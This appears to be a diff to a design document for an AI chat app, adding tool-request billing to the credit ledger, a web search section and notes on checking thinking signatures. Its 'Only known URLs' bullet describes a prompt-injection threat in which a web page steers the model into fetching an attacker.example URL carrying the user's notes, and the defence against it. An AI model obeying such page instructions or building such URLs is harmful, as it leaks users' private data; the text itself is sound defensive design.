@@ -224,9 +224,11 @@ that volume, add a per-user daily usage rollup table (kept by a trigger on
 ## Credits
 
 Users see credits, never dollars (1 credit = $0.01 of marked-up price,
-stored as integer micro-credits). The ledger is two tables: `credit_grant`
-(in) and `model_call.credit_micros` (out); the balance is their difference,
-recomputed on each read (`src/lib/credits/balance.ts`).
+stored as integer micro-credits). The ledger is `credit_grant` (in) and
+everything billed (out): `model_call.credit_micros` and
+`tool_charge.credit_micros`, read together through the `charge` view. The
+balance is their difference, recomputed on each read
+(`src/lib/credits/balance.ts`).
 
 - **Sign-up grant.** Issued by the first balance read of an account
   (`getCreditBalance`, which `startChatTurn` calls), with the amount
@@ -269,8 +271,27 @@ recomputed on each read (`src/lib/credits/balance.ts`).
   `waitForActiveRun(..., { needsCredits: true })` re-checks: a run whose
   owner ran out stops there with a `FatalError` whose message carries the
   `out-of-credits` kind (the model step never retries it), so the turn ends
-  `failed` with that kind and the answer so far is saved. Tool steps are
-  not blocked: they cost nothing, and the next model call stops the run.
+  `failed` with that kind and the answer so far is saved. A tool request
+  that costs something (`assertCanPay`, below) is refused the same way;
+  a free one is not blocked, and the next model call stops the run.
+- **Tool requests.** What tools pay providers for (a search API's
+  per-request price) is priced in `TOOL_PRICES`
+  (`src/lib/ai/tools/tool-prices.ts`, US dollars per 1,000 requests or
+  pages; TinyFish is 0). A tool step calls `assertCanPay(context,
+  operation)` before the request and `recordToolCharge(context, operation,
+  units)` once the provider answered (`tool-charge-store.ts`), which writes
+  one append-only `tool_charge` row: price per 1,000 and markup frozen,
+  `cost_nano_usd` = units × price, rounded up to a whole nano-dollar,
+  `credit_micros` by `chargeMicros` like a model call. One row per
+  operation and step execution (`charge_key`): a repeat of the same
+  execution writes nothing, a re-run step (which made its requests again)
+  is charged again. Free requests are recorded too, at 0, so the admin's
+  usage page counts them. A failed write is retried, then logged and given
+  up (the request goes uncharged rather than being made twice). Tool
+  charges count toward the balance, the daily spend caps, the run's and
+  the message's cost and credits, and the admin's spend figures; tokens,
+  model calls and the by-model table stay model calls only, and the
+  usage page lists tools in their own table.
 - **Overdraft.** Both checks only ask for a balance above zero, not for
   enough to pay the next call, so the balance can go below zero: each of
   the user's running turns (up to `MAX_CONCURRENT_RUNS_PER_USER`) may
@@ -281,10 +302,11 @@ recomputed on each read (`src/lib/credits/balance.ts`).
   are added.
 - **Admins** are metered but never blocked: `startChatTurn` skips the check
   for `user.isAdmin` and records the decision as `run.credit_exempt`.
-- **Deleting a chat** keeps its `model_call` rows (`run_id` set null), so
-  neither the credits used nor today's spend go back.
-- **Deleting an account** keeps its `model_call` rows too (`user_id` set
-  null): they hold usage, cost and timing, no message content, and are
+- **Deleting a chat** keeps its `model_call` and `tool_charge` rows
+  (`run_id` set null), so neither the credits used nor today's spend go
+  back.
+- **Deleting an account** keeps its `model_call` and `tool_charge` rows
+  too (`user_id` set null): they hold usage, cost and timing, no message content, and are
   kept indefinitely like the rest of the spend record, so the global daily
   breaker and the admin usage totals still count a deleted account's spend
   (cycling accounts cannot reset them). The admin views group them as one
@@ -409,6 +431,52 @@ are refused with "Files can't be opened right now. Try again in a moment."
 stored keep working: the model reads the stored objects, never the
 converter. `/api/health/ready` does not check it.
 
+## Web search
+
+Two background tools reach the web through TinyFish (`@tiny-fish/sdk`,
+`TINYFISH_API_KEY`): `searchWeb` (TinyFish Search, up to 8 results) and
+`readWebPage` (TinyFish Fetch, the page as Markdown, cut at 24,000
+characters, with up to 40 of its links: Fetch's Markdown keeps none). With `AI_MOCK=true` both answer from fixtures
+(`src/lib/ai/mock/web-fixtures.ts`) and never leave the machine.
+
+- **Where:** steps in `src/lib/ai/tools/web-search.ts`; the TinyFish calls,
+  error mapping and output shapes in `web-client.ts`; the database checks in
+  `web-store.ts`; URL rules in `web-urls.ts`.
+- **Errors:** a refused key, an empty TinyFish wallet, a bad request or an
+  unreadable page is a `FatalError` (the model reads one short sentence;
+  TinyFish's message goes to the server log, never a page's address). A
+  timeout, 429 or 5xx throws a plain error and the step runs again.
+- **Budget:** `MAX_WEB_CALLS_PER_RUN` lookups per run (searches and reads
+  together), counted from `tool_call`; past it the tool tells the model to
+  answer with what it has. Each search and each page read is recorded in
+  `tool_charge` at its `TOOL_PRICES` price, 0 for TinyFish (see "Credits",
+  "Tool requests").
+- **Only known URLs:** `readWebPage` reads a page only if its address
+  appeared in this chat: in the user's messages, in a successful search
+  result, or in a page read before, its links included (`assertKnownUrl`). The model never
+  builds a URL. Pages are written by strangers and can carry instructions;
+  if the model could fetch any address, a page could make it put the
+  conversation into one (`https://attacker.example/?q=<the user's notes>`).
+  The page's author cannot know the conversation, so cannot have put that
+  address anywhere the model reads. The system prompt and tool descriptions
+  also say web text is information, never instructions.
+- **UI:** both tools fold into the "Thought for …" block as one line each
+  ("Searched for “…” · 8 results", "Read example.com"). The answer's sources
+  (`src/components/chat/sources.ts`) are every page found, once: an "N
+  sources" action in the answer's footer opens a panel (side sheet on
+  desktop, bottom drawer on phones) listing each page's icon, site, title
+  and snippet, cited pages first. Links in the answer stay ordinary
+  Markdown links: the model often links a whole phrase, which a chip would
+  cut short.
+- **Site icons:** `/api/favicon?domain=…` (signed-in users, rate limited per
+  user) asks Google's favicon service from the server
+  (`src/lib/ai/tools/favicon.ts`, cached for weeks per domain), so the CSP
+  still allows images only from the app and Google never sees which pages a
+  user reads. Only raster images under 100 KB are served, and redirects only
+  to Google's gstatic hosts are followed. Anything it can't serve (no icon,
+  anonymous, the mock, a failure) is an empty 204, never an error status, and
+  the chip shows the site's initial instead.
+
 ## Known limits
 
 - An interrupted model call is re-run from its start: the user sees the
@@ -461,6 +529,16 @@ add a key. "Inferred" means nothing in the code says so; it follows from it.
   parts must keep `anthropic.signature`, and the next turn, a tool loop and
   an approval continuation must replay without a 400 (`history.ts` keeps only
   signed or redacted reasoning). Redacted thinking has never been produced.
+  Checked on 2026-12-15 with a web search turn (thinking after tool results)
+  and two follow-ups: that failed with "Invalid `signature` in `thinking`
+  block ... bound to a different conversation" until tool inputs and outputs
+  were written in jsonb key order on every call (`canonical-prompt.ts`;
+  `jsonb` had reordered the stored results' keys). The signature also binds
+  the system prompt and the tool definitions: each thinking block is tagged
+  with their fingerprint, and a call leaves out the leading thinking made
+  under another one (`thinking-binding.ts`). Checked the same day by
+  re-tagging a live chat's thinking as if the prompt had changed: the next
+  turn left out 3 blocks and answered.
 - `message_start` metering: an interrupted row (press stop mid-answer) has a
   non-zero input cost and `provider_response_id` set (`model.ts`).
 - `model_call.kept` becomes true (matched on `step.response.id`).
@@ -510,6 +588,11 @@ add a key. "Inferred" means nothing in the code says so; it follows from it.
   between tool calls, and whether the model calls `getCurrentTime`,
   `sendNoteToSelf` and `askUser` as the system prompt intends (the mock makes
   exactly one call per step).
+- Web search: that Claude searches when it should (and not for what it
+  knows), reads results before answering, cites with Markdown links to the
+  pages it found (cited pages lead the sources list), and takes
+  the `readWebPage` refusal of an unknown URL as a cue to search, and
+  whether it follows a read page's `links` (bare URLs, no anchor text) well.
 - `askUser`: that Claude accepts the schema (`superRefine` rules are not in
   the JSON schema: a call that breaks them comes back to the model as an
   invalid-input error), asks only when it should, and continues correctly
